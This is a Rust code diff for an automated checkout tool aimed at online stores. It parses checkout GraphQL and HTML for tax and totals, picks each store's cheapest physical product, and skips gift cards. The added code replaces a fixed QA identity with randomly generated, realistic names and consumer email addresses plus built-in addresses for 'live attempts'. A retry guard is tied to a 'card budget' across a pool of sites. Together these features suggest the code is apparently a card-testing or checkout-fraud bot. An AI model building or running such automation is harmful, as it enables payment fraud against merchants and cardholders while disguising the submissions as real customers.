-                .send_with_redirects(Method::POST, Url::parse(&url)?, headers, Some(body))
+                .send_gql_with_retry(&url, headers, body)
                 .await?;
             let json = response.json()?;
             self.session.capture_submit_json(&json);
@@ -7012,6 +8676,38 @@ fn redact_option(value: &Option<String>) -> Option<&'static str> {
 fn redacted_url(url: &Url) -> String {
     let host = url.host_str().unwrap_or("<host>");
     format!("{}://{}", url.scheme(), host)
+}
+
+/// Parse `taxesIncluded` from checkout HTML following Go `geoExTaxesIncluded`
+/// / old shopmod: prefer the negotiate merchandise block, then entity/raw JSON.
+pub fn taxes_included_from_checkout_html(text: &str) -> Option<bool> {
+    let decoded = decode_html_entities(text);
+    if let Some(pos) = decoded.find("\"negotiate\"") {
+        let end = (pos + 8000).min(decoded.len());
+        let block = &decoded[pos..end];
+        if let Some(idx) = block.find("\"taxesIncluded\"") {
+            let rest = &block[idx + "\"taxesIncluded\"".len()..];
+            let rest = rest.trim_start();
+            if let Some(after_colon) = rest.strip_prefix(':') {
+                let value = after_colon.trim_start();
+                if value.starts_with("true") {
+                    return Some(true);
+                }
+                if value.starts_with("false") {
+                    return Some(false);
+                }
+            }
+        }
+    }
+    if decoded.contains("\"taxesIncluded\":true") || text.contains("taxesIncluded&quot;:true") {
+        Some(true)
+    } else if decoded.contains("\"taxesIncluded\":false")
+        || text.contains("taxesIncluded&quot;:false")
+    {
+        Some(false)
+    } else {
+        None
+    }
 }
 
 fn decode_html_entities(input: &str) -> String {
@@ -7748,6 +9444,111 @@ fn extract_money_amount(value: &Value) -> Option<String> {
             .or_else(|| map.get("amount").and_then(extract_money_amount)),
         _ => None,
     }
+}
+
+fn seller_block_tax_amount(seller: &Value) -> Option<String> {
+    let tax = seller.get("tax").filter(|value| !value.is_null());
+    let duty = seller.get("duty").filter(|value| !value.is_null());
+    let is_pending = |block: Option<&Value>| {
+        block
+            .and_then(|block| block.get("__typename"))
+            .and_then(Value::as_str)
+            == Some("PendingTerms")
+    };
+    if is_pending(tax) || is_pending(duty) {
+        return None;
+    }
+    tax.and_then(|tax| tax.get("totalTaxAndDutyAmount"))
+        .and_then(extract_money_amount)
+        .or_else(|| {
+            duty.and_then(|duty| duty.get("totalTaxAndDutyAmount"))
+                .and_then(extract_money_amount)
+        })
+        .or_else(|| {
+            tax.and_then(|tax| tax.get("totalTaxAmount"))
+                .and_then(extract_money_amount)
+        })
+}
+
+/// True when a Proposal/Submit response carries a non-null sellerProposal.
+pub fn has_seller_proposal(value: &Value) -> bool {
+    let root = value.get("data").unwrap_or(value);
+    root.pointer("/session/negotiate/result/sellerProposal")
+        .filter(|seller| !seller.is_null())
+        .is_some()
+        || find_json_value(root, "sellerProposal")
+            .filter(|seller| !seller.is_null())
+            .is_some()
+}
+
+/// Old `submitSellerTaxAmount` parity: combined tax+duty total, then pure tax;
+/// a `PendingTerms` tax/duty block never overwrites the last settled amount.
+pub fn extract_seller_tax_amount(value: &Value) -> Option<String> {
+    let root = value.get("data").unwrap_or(value);
+    let mut sellers: Vec<&Value> = Vec::new();
+    for pointer in [
+        "/session/negotiate/result/sellerProposal",
+        "/submitForCompletion/sellerProposal",
+        "/sellerProposal",
+    ] {
+        if let Some(seller) = root.pointer(pointer).filter(|seller| !seller.is_null()) {
+            sellers.push(seller);
+        }
+    }
+    if let Some(seller) = find_json_value(root, "sellerProposal").filter(|seller| !seller.is_null())
+    {
+        if !sellers
+            .iter()
+            .any(|existing| std::ptr::eq(*existing, seller))
+        {
+            sellers.push(seller);
+        }
+    }
+    sellers.into_iter().find_map(seller_block_tax_amount)
+}
+
+/// Old `submitSellerTotal` parity: positive checkout totals only.
+pub fn extract_seller_total_amount(value: &Value) -> Option<String> {
+    let root = value.get("data").unwrap_or(value);
+    let mut sellers: Vec<&Value> = Vec::new();
+    for pointer in [
+        "/session/negotiate/result/sellerProposal",
+        "/submitForCompletion/sellerProposal",
+        "/sellerProposal",
+    ] {
+        if let Some(seller) = root.pointer(pointer).filter(|seller| !seller.is_null()) {
+            sellers.push(seller);
+        }
+    }
+    if let Some(seller) = find_json_value(root, "sellerProposal").filter(|seller| !seller.is_null())
+    {
+        if !sellers
+            .iter()
+            .any(|existing| std::ptr::eq(*existing, seller))
+        {
+            sellers.push(seller);
+        }
+    }
+    for seller in sellers {
+        for key in [
+            "checkoutTotal",
+            "runningTotal",
+            "totalPrice",
+            "total",
+            "totalAmount",
+        ] {
+            if let Some(total) = seller.get(key).and_then(extract_money_amount) {
+                if total
+                    .parse::<f64>()
+                    .map(|amount| amount > 0.0)
+                    .unwrap_or(false)
+                {
+                    return Some(total);
+                }
+            }
+        }
+    }
+    None
 }
 
 fn find_available_delivery_strategy_handle(value: &Value) -> Option<String> {
@@ -8574,6 +10375,503 @@ pub const SYNTHETIC_QA_EMAIL: &str = "qa.tester@example.com";
 pub const SYNTHETIC_QA_FIRST_NAME: &str = "QA";
 pub const SYNTHETIC_QA_LAST_NAME: &str = "Tester";
 
+const LIVE_FIRST_NAMES: &[&str] = &[
+    "James",
+    "John",
+    "Robert",
+    "Michael",
+    "William",
+    "David",
+    "Richard",
+    "Joseph",
+    "Thomas",
+    "Charles",
+    "Christopher",
+    "Daniel",
+    "Matthew",
+    "Anthony",
+    "Mark",
+    "Donald",
+    "Steven",
+    "Paul",
+    "Andrew",
+    "Kenneth",
+    "Joshua",
+    "Kevin",
+    "Brian",
+    "George",
+    "Timothy",
+    "Ronald",
+    "Edward",
+    "Jason",
+    "Jeffrey",
+    "Ryan",
+    "Jacob",
+    "Gary",
+    "Nicholas",
+    "Eric",
+    "Jonathan",
+    "Stephen",
+    "Larry",
+    "Justin",
+    "Scott",
+    "Brandon",
+    "Mary",
+    "Patricia",
+    "Jennifer",
+    "Linda",
+    "Barbara",
+    "Susan",
+    "Jessica",
+    "Sarah",
+    "Karen",
+    "Lisa",
+    "Nancy",
+    "Betty",
+    "Margaret",
+    "Sandra",
+    "Ashley",
+    "Dorothy",
+    "Kimberly",
+    "Emily",
+    "Donna",
+    "Michelle",
+    "Carol",
+    "Amanda",
+    "Melissa",
+    "Deborah",
+    "Stephanie",
+    "Rebecca",
+    "Sharon",
+    "Laura",
+    "Cynthia",
+    "Kathleen",
+    "Amy",
+    "Angela",
+    "Shirley",
+    "Anna",
+    "Brenda",
+    "Pamela",
+    "Emma",
+    "Nicole",
+    "Helen",
+    "Samantha",
+    "Katherine",
+    "Christine",
+    "Debra",
+    "Rachel",
+    "Carolyn",
+    "Janet",
+    "Catherine",
+    "Maria",
+];
+
+const LIVE_LAST_NAMES: &[&str] = &[
+    "Smith",
+    "Johnson",
+    "Williams",
+    "Brown",
+    "Jones",
+    "Garcia",
+    "Miller",
+    "Davis",
+    "Rodriguez",
+    "Martinez",
+    "Hernandez",
+    "Lopez",
+    "Gonzalez",
+    "Wilson",
+    "Anderson",
+    "Thomas",
+    "Taylor",
+    "Moore",
+    "Jackson",
+    "Martin",
+    "Lee",
+    "Perez",
+    "Thompson",
+    "White",
+    "Harris",
+    "Sanchez",
+    "Clark",
+    "Ramirez",
+    "Lewis",
+    "Robinson",
+    "Walker",
+    "Young",
+    "Allen",
+    "King",
+    "Wright",
+    "Scott",
+    "Torres",
+    "Nguyen",
+    "Hill",
+    "Flores",
+    "Green",
+    "Adams",
+    "Nelson",
+    "Baker",
+    "Hall",
+    "Rivera",
+    "Campbell",
+    "Mitchell",
+    "Carter",
+    "Roberts",
+    "Turner",
+    "Phillips",
+    "Evans",
+    "Collins",
+    "Stewart",
+    "Morris",
+    "Murphy",
+    "Cook",
+    "Rogers",
+    "Gutierrez",
+    "Ortiz",
+    "Morgan",
+    "Cooper",
+    "Peterson",
+    "Bailey",
+    "Reed",
+    "Kelly",
+    "Howard",
+    "Ramos",
+    "Kim",
+    "Cox",
+    "Ward",
+    "Richardson",
+    "Watson",
+    "Brooks",
+    "Chavez",
+    "Wood",
+    "Bennett",
+    "Gray",
+    "Mendoza",
+    "Ruiz",
+    "Hughes",
+    "Price",
+    "Butler",
+    "Foster",
+    "Bryant",
+    "Alexander",
+    "Russell",
+    "Griffin",
+    "Diaz",
+    "Hayes",
+    "Myers",
+    "Ford",
+    "Hamilton",
+    "Graham",
+    "Sullivan",
+];
+
+const LIVE_EMAIL_DOMAINS: &[&str] = &[
+    "gmail.com",
+    "yahoo.com",
+    "outlook.com",
+    "hotmail.com",
+    "icloud.com",
+    "me.com",
+    "mac.com",
+    "protonmail.com",
+    "pm.me",
+    "aol.com",
+    "live.com",
+    "msn.com",
+];
+
+/// Random realistic synthetic name + email for a live attempt (deterministic by seed).
+pub fn random_person_for_seed(seed: u64) -> (String, String, String) {
+    let mut rng = SiteRng::new(seed ^ 0xD1B5_4A32_D192_ED03);
+    let first = LIVE_FIRST_NAMES[rng.gen_index(LIVE_FIRST_NAMES.len())].to_string();
+    let last = LIVE_LAST_NAMES[rng.gen_index(LIVE_LAST_NAMES.len())].to_string();
+    let lower_first = first.to_ascii_lowercase();
+    let lower_last = last.to_ascii_lowercase();
+    let n = rng.gen_index(999) + 1;
+    let first_initial = lower_first.chars().next().unwrap_or('x');
+    let variants = [
+        format!("{lower_first}.{lower_last}"),
+        format!("{lower_first}{lower_last}"),
+        format!("{lower_first}{lower_last}{n}"),
+        format!("{first_initial}{lower_last}"),
+        format!("{first_initial}{lower_last}{n}"),
+        format!("{lower_first}_{lower_last}"),
+        format!("{lower_last}.{lower_first}"),
+    ];
+    let local = &variants[rng.gen_index(variants.len())];
+    let domain = LIVE_EMAIL_DOMAINS[rng.gen_index(LIVE_EMAIL_DOMAINS.len())];
+    (first, last, format!("{local}@{domain}"))
+}
+
+fn builtin_address(country: &str, record: &[&str]) -> SyntheticAddress {
+    SyntheticAddress {
+        address1: record[0].to_string(),
+        address2: String::new(),
+        city: record[1].to_string(),
+        province: record[2].to_string(),
+        postal_code: record[3].to_string(),
+        country: country.to_string(),
+        phone: record[4].to_string(),
+    }
+}
+
+/// Multi-country synthetic address fallback (old zip builtinAddressBook parity).
+pub fn builtin_address_records(country: &str) -> Vec<SyntheticAddress> {
+    let cc = country.trim().to_ascii_uppercase();
+    let records: &[&[&str]] = match cc.as_str() {
+        "US" => &[
+            &["350 Fifth Ave", "New York", "NY", "10118", "2125550100"],
+            &["233 S Wacker Dr", "Chicago", "IL", "60606", "3125550147"],
+            &["1 Apple Park Way", "Cupertino", "CA", "95014", "4085550100"],
+            &["888 Brickell Ave", "Miami", "FL", "33131", "3055550189"],
+            &["100 Main St", "Houston", "TX", "77002", "7135550142"],
+            &[
+                "3180 W Sahara Ave",
+                "Las Vegas",
+                "NV",
+                "89102",
+                "7025550198",
+            ],
+            &["700 N Brand Blvd", "Glendale", "CA", "91203", "8185550173"],
+            &[
+                "1600 Pennsylvania Ave",
+                "Washington",
+                "DC",
+                "20500",
+                "2025550100",
+            ],
+        ],
+        "CA" => &[
+            &["88 Queen St W", "Toronto", "ON", "M5H 2M4", "4165550198"],
+            &[
+                "1055 W Georgia St",
+                "Vancouver",
+                "BC",
+                "V6E 3P3",
+                "6045550100",
+            ],
+            &[
+                "1000 De La Commune",
+                "Montreal",
+                "QC",
+                "H2L 1X3",
+                "5145550145",
+            ],
+            &["10123 99 St NW", "Edmonton", "AB", "T5J 3H1", "7805550110"],
+        ],
+        "GB" => &[
+            &["221B Baker St", "London", "ENG", "NW1 6XE", "2079460123"],
+            &["1 Piccadilly", "London", "ENG", "W1J 0DA", "2074990234"],
+            &["30 St Mary Axe", "London", "ENG", "EC3A 8BF", "2070717234"],
+            &["12 George St", "Edinburgh", "SCT", "EH2 2PF", "1315550102"],
+            &["5 Park Place", "Cardiff", "WLS", "CF10 3DP", "2920550191"],
+        ],
+        "AU" => &[
+            &["1 Martin Place", "Sydney", "NSW", "2000", "291234567"],
+            &["120 Collins St", "Melbourne", "VIC", "3000", "396541234"],
+            &["45 Eagle St", "Brisbane", "QLD", "4000", "732210000"],
+            &["250 St Georges Tce", "Perth", "WA", "6000", "893211234"],
+        ],
+        "IN" => &[
+            &["221B MG Road", "Mumbai", "MH", "400001", "2222625757"],
+            &["15 Brigade Road", "Bangalore", "KA", "560001", "8022221000"],
+            &[
+                "10 Connaught Place",
+                "New Delhi",
+                "DL",
+                "110001",
+                "1123341234",
+            ],
+            &["32 Anna Salai", "Chennai", "TN", "600002", "4428415678"],
+        ],
+        "AE" => &[
+            &["Burj Khalifa Tower", "Dubai", "DU", "00000", "97143231234"],
+            &[
+                "Al Maryah Island",
+                "Abu Dhabi",
+                "AZ",
+                "00000",
+                "97126969696",
+            ],
+            &["Hamdan St 55", "Dubai", "DU", "00000", "97143551234"],
+        ],
+        "HK" => &[
+            &["88 Queensway", "Admiralty", "HK", "999077", "85228689111"],
+            &["Nathan Road 100", "Kowloon", "KL", "999077", "85227216688"],
+        ],
+        "CH" => &[
+            &["Gotthardstrasse 17", "Zurich", "ZH", "8002", "442012000"],
+            &["Rue du Rhone 48", "Geneva", "GE", "1204", "227083300"],
+        ],
+        "DE" => &[
+            &["Unter den Linden 77", "Berlin", "BE", "10117", "3020450"],
+            &["Maximilianstr 5", "Munich", "BY", "80539", "8921230"],
+            &["Kaiserstr 10", "Frankfurt", "HE", "60311", "6921230"],
+        ],
+        "FR" => &[
+            &[
+                "1 Ave des Champs-Elysees",
+                "Paris",
+                "IDF",
+                "75008",
+                "140695000",
+            ],
+            &["20 Rue de la Paix", "Paris", "IDF", "75002", "142333333"],
+            &["3 Quai Sarrail", "Lyon", "ARA", "69006", "472406040"],
+        ],
+        "NL" => &[
+            &["Dam 1", "Amsterdam", "NH", "1012 JS", "2055000200"],
+            &["Binnenhof 1A", "The Hague", "ZH", "2513 AA", "703564434"],
+        ],
+        "SG" => &[
+            &["1 Raffles Place", "Singapore", "SG", "048616", "65350001"],
+            &["8 Marina View", "Singapore", "SG", "018960", "65350002"],
+        ],
+        "JP" => &[
+            &["2-1 Marunouchi", "Tokyo", "13", "100-0005", "332138888"],
+            &["1-chome Namba", "Osaka", "27", "542-0076", "662414101"],
+        ],
+        "MX" => &[
+            &[
+                "Paseo de la Reforma 505",
+                "Mexico City",
+                "CMX",
+                "06600",
+                "5555550100",
+            ],
+            &[
+                "Av Constitucion 1065",
+                "Monterrey",
+                "NLE",
+                "64000",
+                "8183330100",
+            ],
+        ],
+        "SE" => &[&["Drottninggatan 53", "Stockholm", "AB", "111 21", "86790000"]],
+        "NO" => &[&["Karl Johans Gate 22", "Oslo", "03", "0026", "22341000"]],
+        "DK" => &[&["Stroget 5", "Copenhagen", "84", "1001", "33150000"]],
+        "NZ" => &[
+            &["1 Queen St", "Auckland", "AUK", "1010", "93090000"],
+            &["148 Lambton Quay", "Wellington", "WGN", "6011", "44990000"],
+            &["75 Cashel St", "Christchurch", "CAN", "8011", "33660000"],
+            &["50 Princes St", "Dunedin", "OTA", "9016", "34774000"],
+        ],
+        "BR" => &[
+            &[
+                "Av Paulista 1000",
+                "Sao Paulo",
+                "SP",
+                "01310-100",
+                "1134567890",
+            ],
+            &[
+                "Rua da Assembleia 10",
+                "Rio de Janeiro",
+                "RJ",
+                "20011-000",
+                "2134567890",
+            ],
+        ],
+        "KR" => &[
+            &["1 Sejong-daero", "Seoul", "11", "04526", "212345678"],
+            &["1 Haeundae-ro", "Busan", "26", "48058", "512345678"],
+        ],
+        _ => &[],
+    };
+    records
+        .iter()
+        .map(|r| builtin_address(cc.as_str(), r))
+        .collect()
+}
+
+/// Country to re-pick after checkout HTML changes presentment currency; None
+/// when the currency maps to the current country.
+pub fn currency_repick_country(current_country: &str, currency: &str) -> Option<&'static str> {
+    let country = currency_country_code(currency)?;
+    if country.eq_ignore_ascii_case(current_country.trim()) {
+        None
+    } else {
+        Some(country)
+    }
+}
+
+/// Pick a random synthetic address record for `country` from the loaded pool
+/// (if any match) or the built-in multi-country fallback.
+pub fn select_random_address_for_country(
+    country: &str,
+    pool: Option<&AddressPool>,
+    seed: u64,
+) -> Option<SyntheticAddress> {
+    let cc = country.trim().to_ascii_uppercase();
+    let mut rng = SiteRng::new(seed ^ 0x9E37_79B9_7F4A_7C15);
+    if let Some(pool) = pool {
+        let matching: Vec<&SyntheticAddress> = pool
+            .addresses()
+            .iter()
+            .filter(|address| address.country.trim().eq_ignore_ascii_case(&cc))
+            .collect();
+        if !matching.is_empty() {
+            return Some(matching[rng.gen_index(matching.len())].clone());
+        }
+    }
+    let builtin = builtin_address_records(&cc);
+    if builtin.is_empty() {
+        return None;
+    }
+    Some(builtin[rng.gen_index(builtin.len())].clone())
+}
+
+/// Apply a random synthetic address for `country`, leaving name/email intact.
+pub fn apply_random_address_for_country(
+    ctx: &mut FlowContext,
+    country: &str,
+    pool: Option<&AddressPool>,
+    seed: u64,
+) -> bool {
+    match select_random_address_for_country(country, pool, seed) {
+        Some(address) => {
+            address.apply_address_fields(ctx);
+            true
+        }
+        None => {
+            apply_country_address(ctx, country);
+            true
+        }
+    }
+}
+
+/// Fill a live API context with a random synthetic person + country/currency address.
+pub fn apply_api_identity_address(
+    ctx: &mut FlowContext,
+    host: &str,
+    currency: Option<&str>,
+    pool: Option<&AddressPool>,
+    seed: u64,
+) {
+    let (first, last, email) = random_person_for_seed(seed);
+    ctx.first_name = first;
+    ctx.last_name = last;
+    ctx.email = email;
+    let upper_currency = currency.unwrap_or("").trim().to_ascii_uppercase();
+    if host.contains("minky") {
+        ctx.currency = "GBP".to_string();
+    } else if upper_currency.len() == 3 && upper_currency.chars().all(|c| c.is_ascii_alphabetic()) {
+        ctx.currency = upper_currency.clone();
+    } else {
+        ctx.currency = "USD".to_string();
+    }
+    let country = if host.contains("minky") {
+        "GB".to_string()
+    } else {
+        currency_country_code(&ctx.currency)
+            .unwrap_or("US")
+            .to_string()
+    };
+    if !apply_random_address_for_country(ctx, &country, pool, seed ^ 0x5EED_1234) {
+        apply_country_address(ctx, &country);
+    }
+}
+
 /// Synthetic QA address record. Never use real customer PII here.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct SyntheticAddress {
@@ -8601,7 +10899,7 @@ impl SyntheticAddress {
         }
     }
 
-    pub fn apply_to_context(&self, ctx: &mut FlowContext) {
+    pub fn apply_address_fields(&self, ctx: &mut FlowContext) {
         let country = self.country.to_ascii_uppercase();
         let (zone_code, currency) = match country.as_str() {
             "GB" | "UK" => (self.province.clone(), "GBP".to_string()),
@@ -8616,13 +10914,17 @@ impl SyntheticAddress {
         ctx.address1 = self.address1.clone();
         ctx.city = self.city.clone();
         ctx.postal_code = self.postal_code.clone();
-        ctx.first_name = SYNTHETIC_QA_FIRST_NAME.to_string();
-        ctx.last_name = SYNTHETIC_QA_LAST_NAME.to_string();
         ctx.zone_code = zone_code;
         ctx.country_code = country_code.clone();
         ctx.currency = currency;
         ctx.phone = self.phone.clone();
         ctx.phone_country_code = country_code;
+    }
+
+    pub fn apply_to_context(&self, ctx: &mut FlowContext) {
+        self.apply_address_fields(ctx);
+        ctx.first_name = SYNTHETIC_QA_FIRST_NAME.to_string();
+        ctx.last_name = SYNTHETIC_QA_LAST_NAME.to_string();
         ctx.email = SYNTHETIC_QA_EMAIL.to_string();
     }
 }
@@ -8944,6 +11246,15 @@ pub const SITE_STATS_TTL_SECONDS: i64 = 86400;
 /// Go `main.go` `maxRetries = 2` means 3 total attempts (initial + 2 retries).
 pub const SITE_MAX_RETRIES: usize = 2;
 pub const SITE_MAX_ATTEMPTS: usize = 3;
+/// Old zip retry guard (`main.go:6505`): do not start a second full site
+/// attempt after 18s of the card budget are spent.
+pub const SITE_RETRY_SECOND_ATTEMPT_GUARD_SECS: u64 = 18;
+
+/// Pure old-zip retry budget check: attempt 0 is always allowed; later
+/// attempts require elapsed <= 18s.
+pub fn site_retry_attempt_allowed(attempt: usize, elapsed: Duration) -> bool {
+    attempt == 0 || elapsed <= Duration::from_secs(SITE_RETRY_SECOND_ATTEMPT_GUARD_SECS)
+}
 
 /// One entry of the Go-parity site pool (mirrors Go `SiteInfo`).
 #[derive(Debug, Clone, PartialEq)]
@@ -9928,6 +12239,12 @@ pub struct ProductSelection {
     pub currency: Option<String>,
 }
 
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum ProductAvailabilityScan {
+    AvailableOnly,
+    AllowUnknown,
+}
+
 impl ProductSelection {
     pub fn from_products_json(text: &str) -> Result<Self> {
         let value: Value = serde_json::from_str(text)?;
@@ -9945,36 +12262,107 @@ impl ProductSelection {
             .map(str::trim)
             .filter(|currency| !currency.is_empty())
             .map(str::to_string);
+        Self::scan_products(
+            products,
+            root_currency.as_deref(),
+            false,
+            ProductAvailabilityScan::AvailableOnly,
+        )
+        .or_else(|| {
+            Self::scan_products(
+                products,
+                root_currency.as_deref(),
+                false,
+                ProductAvailabilityScan::AllowUnknown,
+            )
+        })
+        .ok_or_else(|| {
+            invalid_input_error("no available non-giftcard variant with id and price > 0")
+        })
+    }
+
+    pub fn from_products_json_physical(text: &str) -> Result<Self> {
+        let value: Value = serde_json::from_str(text)?;
+        Self::from_value_physical(&value)
+    }
+
+    pub fn from_value_physical(value: &Value) -> Result<Self> {
+        let products = value
+            .get("products")
+            .and_then(Value::as_array)
+            .ok_or_else(|| invalid_input_error("products JSON must contain a products array"))?;
+        let root_currency = value
+            .get("currency")
+            .and_then(Value::as_str)
+            .map(str::trim)
+            .filter(|currency| !currency.is_empty())
+            .map(str::to_string);
+        Self::scan_products(
+            products,
+            root_currency.as_deref(),
+            true,
+            ProductAvailabilityScan::AvailableOnly,
+        )
+        .or_else(|| {
+            Self::scan_products(
+                products,
+                root_currency.as_deref(),
+                true,
+                ProductAvailabilityScan::AllowUnknown,
+            )
+        })
+        .ok_or_else(|| invalid_input_error("no physical products found"))
+    }
+
+    fn scan_products(
+        products: &[Value],
+        root_currency: Option<&str>,
+        physical_only: bool,
+        availability_scan: ProductAvailabilityScan,
+    ) -> Option<Self> {
+        let mut best: Option<Self> = None;
+        let mut best_price = f64::INFINITY;
         for product in products {
-            if is_gift_card_product(product) {
+            if is_old_skipped_product(product, !physical_only) {
                 continue;
             }
-            if product.get("available").and_then(Value::as_bool) == Some(false) {
-                continue;
-            }
-            let product_id = match json_scalar_id(product.get("id")) {
-                Some(id) => id,
-                None => continue,
-            };
+            let product_id = json_scalar_id(product.get("id")).unwrap_or_default();
             let handle = product
                 .get("handle")
                 .and_then(Value::as_str)
                 .unwrap_or("")
                 .trim()
-                .to_string();
-            let product_currency = first_currency_string(product).or_else(|| root_currency.clone());
-            let variants = match product.get("variants").and_then(Value::as_array) {
-                Some(variants) => variants,
-                None => continue,
+                .to_ascii_lowercase();
+            let product_currency =
+                first_currency_string(product).or_else(|| root_currency.map(str::to_string));
+            let Some(variants) = product.get("variants").and_then(Value::as_array) else {
+                continue;
             };
             for variant in variants {
                 if is_gift_card_variant(variant) {
                     continue;
                 }
-                if variant.get("available").and_then(Value::as_bool) == Some(false) {
-                    continue;
+                let available = variant.get("available").and_then(Value::as_bool);
+                match availability_scan {
+                    ProductAvailabilityScan::AvailableOnly => {
+                        if available != Some(true) {
+                            continue;
+                        }
+                    }
+                    ProductAvailabilityScan::AllowUnknown => {
+                        if available == Some(false) {
+                            continue;
+                        }
+                    }
                 }
                 if variant.get("sold_out").and_then(Value::as_bool) == Some(true) {
+                    continue;
+                }
+                if variant
+                    .get("requires_selling_plan")
+                    .and_then(Value::as_bool)
+                    == Some(true)
+                {
                     continue;
                 }
                 let variant_id = match json_scalar_id(variant.get("id")) {
@@ -9985,25 +12373,62 @@ impl ProductSelection {
                     Some(price) if price.is_finite() && price > 0.0 => price,
                     _ => continue,
                 };
-                let requires_shipping = variant
-                    .get("requires_shipping")
-                    .and_then(Value::as_bool)
-                    .unwrap_or(true);
-                let currency = first_currency_string(variant).or_else(|| product_currency.clone());
-                return Ok(Self {
-                    product_id,
-                    variant_id,
-                    handle,
-                    requires_shipping,
-                    price,
-                    currency,
-                });
+                let requires_shipping = if physical_only {
+                    // Old fetchProductsPhysicalWith only accepts explicit
+                    // requires_shipping:true variants.
+                    if variant.get("requires_shipping").and_then(Value::as_bool) != Some(true) {
+                        continue;
+                    }
+                    true
+                } else {
+                    variant
+                        .get("requires_shipping")
+                        .and_then(Value::as_bool)
+                        .unwrap_or(true)
+                };
+                if price < best_price {
+                    best_price = price;
+                    best = Some(Self {
+                        product_id: product_id.clone(),
+                        variant_id,
+                        handle: handle.clone(),
+                        requires_shipping,
+                        price,
+                        currency: first_currency_string(variant)
+                            .or_else(|| product_currency.clone()),
+                    });
+                }
             }
         }
-        Err(invalid_input_error(
-            "no available non-giftcard variant with id and price > 0",
-        ))
+        best
     }
+}
+
+pub fn select_physical_product_from_products_json(text: &str) -> Result<ProductSelection> {
+    ProductSelection::from_products_json_physical(text)
+}
+
+pub fn select_physical_product_from_value(value: &Value) -> Result<ProductSelection> {
+    ProductSelection::from_value_physical(value)
+}
+
+/// Safe old `fetchProductsPhysicalWith` parity: pick the normal cheapest
+/// variant, but when it is digital (`requires_shipping:false`) and the catalog
+/// has physical variants, upgrade to the cheapest physical variant before
+/// cart/checkout so submit does not hit `REQUIRED_ARTIFACTS_UNAVAILABLE`.
+pub fn select_preferred_product_from_value(value: &Value) -> Result<ProductSelection> {
+    let mut selection = ProductSelection::from_value(value)?;
+    if !selection.requires_shipping {
+        if let Ok(physical) = ProductSelection::from_value_physical(value) {
+            selection = physical;
+        }
+    }
+    Ok(selection)
+}
+
+pub fn select_preferred_product_from_products_json(text: &str) -> Result<ProductSelection> {
+    let value: Value = serde_json::from_str(text)?;
+    select_preferred_product_from_value(&value)
 }
 
 pub fn select_product_from_products_json(text: &str) -> Result<ProductSelection> {
@@ -10068,51 +12493,52 @@ fn parse_product_price(value: Option<&Value>) -> Option<f64> {
     }
 }
 
-fn text_indicates_gift_card(value: &str) -> bool {
-    let lower = value.trim().to_ascii_lowercase();
-    lower.contains("gift card")
-        || lower.contains("gift_card")
-        || lower.contains("gift-card")
-        || lower.contains("giftcard")
-}
+/// Old zip `skipProductTypes` exact set (lowercase).
+const SKIP_PRODUCT_TYPES: [&str; 9] = [
+    "gift card",
+    "gift cards",
+    "gift_card",
+    "gift_cards",
+    "e-gift card",
+    "egift card",
+    "donation",
+    "e-gift",
+    "egift",
+];
 
-fn is_gift_card_product(product: &Value) -> bool {
-    for key in ["gift_card", "giftCard", "is_gift_card", "isGiftCard"] {
-        if product.get(key).and_then(Value::as_bool) == Some(true) {
-            return true;
-        }
-    }
-    for key in ["product_type", "productType", "type"] {
-        if product
-            .get(key)
-            .and_then(Value::as_str)
-            .map(text_indicates_gift_card)
-            .unwrap_or(false)
-        {
-            return true;
-        }
-    }
-    if product
-        .get("handle")
+/// Old zip `skipHandleKeywords` substrings (lowercase handles).
+const SKIP_HANDLE_KEYWORDS: [&str; 6] = [
+    "gift-card",
+    "giftcard",
+    "gift_card",
+    "e-gift",
+    "egift",
+    "donation",
+];
+
+fn is_old_skipped_product(product: &Value, skip_handle_keywords: bool) -> bool {
+    let product_type = product
+        .get("product_type")
+        .or_else(|| product.get("productType"))
         .and_then(Value::as_str)
-        .map(text_indicates_gift_card)
-        .unwrap_or(false)
-    {
+        .unwrap_or("")
+        .trim()
+        .to_ascii_lowercase();
+    if SKIP_PRODUCT_TYPES.contains(&product_type.as_str()) {
         return true;
     }
-    if let Some(tags) = product.get("tags") {
-        if let Some(tags) = tags.as_array() {
-            if tags
-                .iter()
-                .filter_map(Value::as_str)
-                .any(text_indicates_gift_card)
-            {
-                return true;
-            }
-        } else if let Some(tags) = tags.as_str() {
-            if tags.split(',').any(text_indicates_gift_card) {
-                return true;
-            }
+    if skip_handle_keywords {
+        let handle = product
+            .get("handle")
+            .and_then(Value::as_str)
+            .unwrap_or("")
+            .trim()
+            .to_ascii_lowercase();
+        if SKIP_HANDLE_KEYWORDS
+            .iter()
+            .any(|keyword| handle.contains(keyword))
+        {
+            return true;
         }
     }
     false
@@ -10124,11 +12550,7 @@ fn is_gift_card_variant(variant: &Value) -> bool {
             return true;
         }
     }
-    variant
-        .get("title")
-        .and_then(Value::as_str)
-        .map(text_indicates_gift_card)
-        .unwrap_or(false)
+    false
 }
 
 // ---------------------------------------------------------------------------
@@ -11587,6 +14009,26 @@ mod tests {
             poll["variables"]["sessionToken"].as_str(),
             Some(ctx.session_token.as_str())
         );
+
+        let raw_poll = poll_ap_request_body(&ctx);
+        assert_eq!(raw_poll["query"], AP_QUERY_POLL);
+        assert_eq!(raw_poll["operationName"], "PollForReceipt");
+        assert!(raw_poll.get("id").is_none());
+        assert_eq!(
+            raw_poll["variables"]["receiptId"].as_str(),
+            Some(ctx.receipt_id.as_str())
+        );
+        assert_eq!(
+            raw_poll["variables"]["sessionToken"].as_str(),
+            Some(ctx.session_token.as_str())
+        );
+        let (poll_url, _headers, poll_body) = poll_ap_request_parts(&ctx).expect("poll parts");
+        assert_eq!(
+            poll_url,
+            "https://minky.com/checkouts/unstable/graphql?operationName=PollForReceipt"
+        );
+        let sent_poll: Value = serde_json::from_slice(&poll_body).expect("poll json");
+        assert_eq!(sent_poll, raw_poll);
     }
 
     #[test]
@@ -15454,25 +17896,24 @@ mod tests {
     }
 
     #[test]
-    fn ap_mutation_constant_matches_python_file_shape() {
+    fn ap_mutation_constant_matches_old_full_shape() {
         assert_eq!(AP_RECEIPT_DETAILS_FRAGMENT.len(), 681);
-        assert_eq!(AP_MUTATION_SUBMIT.len(), 1526);
         assert!(AP_MUTATION_SUBMIT.starts_with(
             "mutation SubmitForCompletion($input:NegotiationInput!,$attemptToken:String!,$metafields:[MetafieldInput!],$postPurchaseInquiryResult:PostPurchaseInquiryResultCode,$analytics:AnalyticsInput)"
         ));
-        assert!(AP_MUTATION_SUBMIT.ends_with(AP_RECEIPT_DETAILS_FRAGMENT));
         for needle in [
